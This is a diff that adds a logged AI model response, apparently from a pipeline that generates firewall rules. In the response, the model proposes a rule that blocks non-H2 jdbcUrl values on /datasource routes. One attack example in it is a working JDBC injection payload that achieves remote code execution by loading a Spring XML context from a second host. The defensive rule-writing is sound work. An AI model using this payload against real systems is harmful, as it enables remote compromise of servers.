@@ -1,0 +1,103 @@
+{
+ "request_sha256": "b57fda92d1c65bbef933fb066d1f6418dce63d43b1fa37ff8ffdda2ebfd5e615",
+ "model_requested": "gemini-3.5-flash-lite",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "parts": [
+      {
+       "functionCall": {
+        "name": "test_patch",
+        "args": {
+         "rules": [
+          {
+           "rationale": "Block H2 datasource requests where jdbcUrl does not start with jdbc:h2.",
+           "methods": [
+            "POST",
+            "PUT",
+            "GET",
+            "DELETE"
+           ],
+           "path": "/datasource",
+           "conditions": [
+            {
+             "negate": true,
+             "value": "jdbc:h2",
+             "operator": "beginsWith",
+             "target": "ARGS:jdbcUrl"
+            }
+           ],
+           "path_match": "route"
+          }
+         ],
+         "benign_examples": [
+          {
+           "method": "POST",
+           "content_type": "application/json",
+           "body": "{\"id\":123}",
+           "target": "/datasource/delete"
+          }
+         ],
+         "spec": {
+          "input_locations": [
+           "json_body"
+          ],
+          "methods": [
+           "POST",
+           "PUT",
+           "GET",
+           "DELETE"
+          ],
+          "surface_scope": "several_routes",
+          "legitimate_traffic": "Legitimate H2 datasource configurations starting with jdbc:h2",
+          "attacker_inputs": "jdbcUrl parameter in JSON body sent to datasource validation/creation endpoints",
+          "vuln_class": "other",
+          "invariant": "H2 datasource jdbcUrl must start with jdbc:h2",
+          "capability": "Execute remote code via H2 datasource configuration with Redshift driver and Spring socketFactory"
+         },
+         "attack_examples": [
+          {
+           "method": "POST",
+           "content_type": "application/json",
+           "target": "/datasource/validate",
+           "body": "{\"driver\":\"com.amazon.redshift.jdbc42.Driver\",\"jdbcUrl\":\"jdbc:redshift://127.0.0.1:6666/testdb;socketFactory=org.springframework.context.support.FileSystemXmlApplicationContext;socketFactoryArg=http://127.0.0.1:5525/exp.xml\"}"
+          }
+         ]
+        },
+        "id": "call_3116611419529237982"
+       },
+       "thoughtSignature": "EqMQCqAQAVjVB3s8L+cSlvSMtSWCwqsE85Ss58xgRnT98+kRssISa90uwjc5kREvG1X7RQAcN1gluyguPQcJrBW/clA0ahapZ4dMlzr36G0y77YSmoUAlkChd3COmPnrE8YR9v5+tUikmIvNLRhkGpbMLGdfTKHCACYfp8J9kF88hL33OTFOnGcc2Al75ucUW9I7ISB0aPQwzzq7IXzBV3rENBhuMnAzpGVatBD05Gi7+KrcyPYKO+GI1vpeHwChdL7oOVad7al9U/7uHSAM4aZHsLknPLFVK/E8UVCHClSOzNecGYsT3gHrfE325OHFOY1O8r64vQMLofaNupFOeDMoHlJQsyYBq8OW6LqqoIdmo9NIw1I/PsVVawNc865TMhQ/bGZ64t5XU9nErkN/4BgW57DCg3cEoaPhOpuhIb/ae7zsLQvTKRtWX/ERDZKabtuFHXds1HkM88SksI4UKJsLoL8Y+R+5jZ7VaBWGO/QN5xLBXg9Syfi2tntBNFMNzt6siBH0qYymusbiI28SNYC5TcQw7YbpfgxM1AWhhl+g+Wx6EwBSmVQ4JgUuj7KN4A/I0ROS+agbpvO4nor1uN11cIQU7cnphIsvkpiiFZvbE3csdVPoss2vBlXHikOVh9KV702wVAakwim5bE+fh2pyCXli7b8ji5ONyPP7pQO4KlJ3E7KBabmFs/4/ZHgG5vzoAYc7oyEyhLwqeelUVl7pGc6aDgPtDPFju/uqSL/rXEmG6nojdrfULhPeUsqRag6cPwvosZLCNjlPsoIreSfB/kBb4034lLGD1DVi6zcwHoMtysoidhggZcqkjZTI3RftTVqnk6A/nnwKLaaHe6OwNEUpFGAw47vsvIIxXIMcJQG8I8zb0DBUhGGcYIrGt6ATGReOaNK5XQaeYYrYCa9cx8u2saaEW5DpocqCRGa41RQH1L4iIojmuHXLrer1/qV5F3Svm2AK4a06o3QoZE+HTolQVq1j8jEUD4zmWDl9rpT+rNhkZ0AiF0Nm75lWrEmBnBw/t0SAUiJtob8/UWQd7KpO6CrI+SQd5qv6X3UpE3+ByLllxv5OqFJW9mZSowgRfaN9NNHJZLxzzZrIrXBBa8sQC0J0qGg7rrcL9cC0po1ImFzVWNZ5AuAwPOhItaoQQ3hHVG1Bo32iUVATKyP1mWaFUnf/XWYg/QY0LqM1sNE7/zZOhT4ex5cV41KyBfx4t6NvpeRldxTpsBM6lvXfPzyc5fTpIe7eRSRa/ndE+U9d1sKw0Igw7eaeKlpv00BLPrBg4mVVThf8HTmlw+6sP/IhNC+cRI0JlGfSTPxHIBZVa+ua3AE7O2RqQSX70cKbWNvcbNGuMhatahBMuui89UeWB6D2RyN5zWuiJMJB8JDD59HiAGMDRYM88xVdcozDSwHjzG00noidPBQUJoHZEJQSq39+7zXOsJL5RzLGoTfDgRcsSY5874DYWdNYf1HA/UTjWDU0lOoGHmezrOl5O5HnCxjUwCD89nO80vIBFRbOFrxi/OrqhXdu0V6zf/0OpG5zWIA9AMk9ZEHWYaGUrCPRmDfVQy5tW0DITYzRE5GWitk37Ziax17liKrmTmWLrvlCWokT5WG6faW92vfVAaL80oBToYdbLcOWW3+Ab37x56a4PI99sPy8UXExza0Nqz2fr/Qr1zo573wuJyMsv6rrbgFZBp4iSVpldPw0lSPhiLFAe/Uz2ZWyJaY71AF4jft0QfozPu4wq9SwEAETM9JDO0+Q53MgmxJTHpocLy3DnwHn2Vg2jLyY18G14mfKYIA9focKJ6HlfO8wnaaYYRscliFephj1uP3qqeMIyI/AfPOWEjAhEoskq6ISwtVBoKzTj+BSEdM66XX6Re/6Rg0Zvoih+nTedslsJUI/ZVLSWWDDdxOpGv9jJT9GqV/xmy1wNLkmVLJWvhfFeVkkNsVFmpncK7Une9cxA55eR9ePySv2kxVmz77l2B5c+FeOMPKL51qcBw9nr9fEO+b9LM9ELrqgC65go8OSHjGYVXQ/31/UU5E+ayK6qW3wnW4Q3VDuRQcn/gpWAK5SgqpxFaOgsaRmqiUCRIvq3AfxFonO/glugpV0pEY90ySnr3L5ZzcmkiR5ceVXYq7PdBybyopIDFcCDrutCB/G72qa6sNQN73msdOtBFou+t0qk+dSdYhx3m55V0RiG3aDsgA/DHHz+8qaiweXSSEm7mlFOR9W+NpBElEHSOh/sA4wAJChsnXvpRyQ0o6DzhnbqrwzEdOe8MzisuVlEZExAmUABYm7wgUI/XpE8v+/b0zo4UvWcjbudNfeR0+H848OyJkUnSv2KDZQUBG1qNvewNokTtvY6gLVtwnVEmgwu3Cz7mnVlx2MTcBXU6W1x1W12eTnzBwT5qczauGlBLlvmHtWvBQRtqz1fYqYjvHrpcjvl5w3cFaSggOA/D/hj6IEEEPgl9DjKPSwAe+9IObDBknMOG/qovi/wZVXioYWcKIZJnyP8A+yrdbIQEIY36VLGXiaMG2Rdd5TorRZl3z7mmSQR9JBdOw52BfpyxLOyf28LbxLK2cMLx6ugX5Ih9QWC8y2oLkC2707byqxjDpWnKcPzJEk4NVppzjkyuiUOZhxuXP22S6lDIsoS0wKoKRN8T2sHJ2KJ029hNMTwt1zOWI2YD5cOf2q3jxQ6V2qG59PjOL43sK7so+PfDyQh+w/w3knWjje/rhfmGt7nTMBq228GVyOLwWGra4i4w7lY5Z4jan0/QdDx/mHR91N6tNGVUpL1CpMqA=="
+      }
+     ],
+     "role": "model"
+    },
+    "finishReason": "STOP",
+    "index": 0,
+    "finishMessage": "Model generated function call(s)."
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 9767,
+   "candidatesTokenCount": 390,
+   "totalTokenCount": 10662,
+   "cachedContentTokenCount": 6100,
+   "promptTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 9767
+    }
+   ],
+   "cacheTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 6100
+    }
+   ],
+   "thoughtsTokenCount": 505,
+   "serviceTier": "standard"
+  },
+  "modelVersion": "gemini-3.5-flash-lite",
+  "responseId": "KFIUa9KAJueUkdUPxKmggAU"
+ }
+}
